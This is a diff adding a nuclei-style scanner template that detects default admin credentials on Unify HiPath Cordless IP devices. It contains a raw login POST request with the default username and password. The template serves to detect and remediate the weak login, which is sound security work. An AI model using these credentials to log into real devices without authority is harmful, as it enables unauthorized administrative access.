@@ -1,0 +1,54 @@
+id: unify-hipath-default-login
+name: Unify HiPath Cordless IP - Default Login
+author: FLX
+severity: high
+description: Default login credentials on the Unify HiPath Cordless IP admin center were discovered.
+tags:
+- default-login
+- unify
+- hipath
+- vuln
+- nuclei
+references:
+- https://wiki.unify.com/images/d/dd/HiPath_Cordless_IP_V1,_Administrator_Documentation.pdf
+info:
+  cwe-id: CWE-522
+  cvss-score: 8.3
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:L
+  remediation: 'Change the default password to a strong password.
+
+    '
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: word
+    words:
+    - /html/wbm_login.html
+- raw:
+  - 'POST /cgi-bin/ikon_button.exe?page=1500&button=51&line=0&eventid=0&WbmSessionId=nosession&Username={{user}}&Password={{pass}}&CountryCode=en&NoSessionTimeout=false&SwitchLanguage=false HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  attack: pitchfork
+  payloads:
+    user:
+    - Unify
+    pass:
+    - 1q21q2
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    words:
+    - '{"success":true'
+    - There is another user logged in
